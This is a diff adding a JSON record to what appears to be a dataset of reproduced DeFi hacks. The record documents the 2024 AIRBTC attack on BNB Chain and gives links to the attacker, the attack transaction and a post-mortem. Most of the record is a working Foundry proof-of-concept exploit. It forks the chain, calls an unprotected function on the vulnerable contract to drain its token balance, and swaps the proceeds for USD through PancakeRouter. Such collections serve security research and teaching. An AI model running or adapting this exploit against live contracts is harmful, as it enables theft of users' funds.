@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240901_airbtc",
+  "slug": "airbtc_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "AIRBTC",
+  "attack_date": "2024-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code : https:bscscan.com/address/0x12050e4355a392162698c6cf30eb8c9e0777300d",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : $6.8k\n// Attacker : https://bscscan.com/address/0xcc116696f9852c238a5c8d3d96418ddba02357fc\n// Attack Contract : https://bscscan.com/address/0x62f57a14c2e8f3ac9db05b81c8170d60f91f1b7a, https://bscscan.com/address/0x86e9f4ca67e72312f5ed668d2fbebc5dc65e9e52\n// Vulnerable Contract : https://bscscan.com/address/0x12050e4355a392162698c6cf30eb8c9e0777300d\n// Attack Tx : https://app.blocksec.com/explorer/tx/bsc/0x00e4bbc86369d67e21b1910c4f9178c8257ce96192039a7839bd4d3593e1cd27\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0x12050e4355a392162698c6cf30eb8c9e0777300d\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1833825098962550802\n// Twitter Guy : https://x.com/TenArmorAlert/status/1833825098962550802\n// Hacking God : N/A\n\n\naddress constant PandaToken = 0x4E93bFCD6378e564C454bF99E130AE10a1C7b2dd;\naddress constant PancakeRouter = 0x10ED43C718714eb63d5aA57B78B54704E256024E;\naddress constant attacker = 0xCC116696F9852C238A5c8D3d96418ddBa02357fc;\naddress constant bsc_usd = 0x55d398326f99059fF775485246999027B3197955;\naddress constant addr = 0x12050E4355a392162698C6cF30eB8c9e0777300d;\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 42157592 - 1);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(0x55d398326f99059fF775485246999027B3197955).balanceOf(attacker), 18);\n        vm.startPrank(attacker, attacker);\n        AttackerC attC = new AttackerC();\n        vm.stopPrank();\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(0x55d398326f99059fF775485246999027B3197955).balanceOf(attacker), 18);\n    }\n}\n\ncontract AttackerC {\n    constructor() {\n        AddrCC a1 = new AddrCC();\n        a1.process(PandaToken, bsc_usd);\n    } \n}\n\ncontract AddrCC {\n    constructor() {}\n\n    function process(address tokenIn, address tokenOut) external {\n        (bool ok1, bytes memory ret1) = tokenIn.staticcall(abi.encodeWithSelector(IERC20(tokenIn).balanceOf.selector, addr));\n        require(ok1 && ret1.length >= 32, \"balanceOf failed\");\n        uint256 bal = abi.decode(ret1, (uint256));\n\n        bytes memory data = abi.encodeWithSelector(bytes4(0x008ea502), uint256(96), bal, address(this), uint256(3), bytes32(hex\"4149520000000000000000000000000000000000000000\"));\n        (bool ok2,) = addr.call(data);\n        require(ok2, \"addr call failed\");\n\n        (bool ok3, bytes memory ret3) = tokenIn.staticcall(abi.encodeWithSelector(IERC20(tokenIn).balanceOf.selector, address(this)));\n        require(ok3 && ret3.length >= 32, \"balanceOf this failed\");\n        uint256 amt = abi.decode(ret3, (uint256));\n\n        (bool ok4,) = tokenIn.call(abi.encodeWithSelector(IERC20(tokenIn).approve.selector, PancakeRouter, amt));\n        require(ok4, \"approve failed\");\n\n        address[] memory path = new address[](2);\n        path[0] = tokenIn;\n        path[1] = tokenOut;\n        (bool ok5,) = PancakeRouter.call(\n            abi.encodeWithSelector(\n                bytes4(keccak256(\"swapExactTokensForTokensSupportingFeeOnTransferTokens(uint256,uint256,address[],address,uint256)\")),\n                amt,\n                0,\n                path,\n                tx.origin,\n                block.timestamp\n            )\n        );\n        require(ok5, \"swap failed\");\n    }\n}\n\ninterface IPandaToken {\n\tfunction approve(address, uint256) external returns (bool);\n\tfunction balanceOf(address) external returns (uint256); \n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-09/AIRBTC_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1833825098962550802"
+    ]
+  }
+}
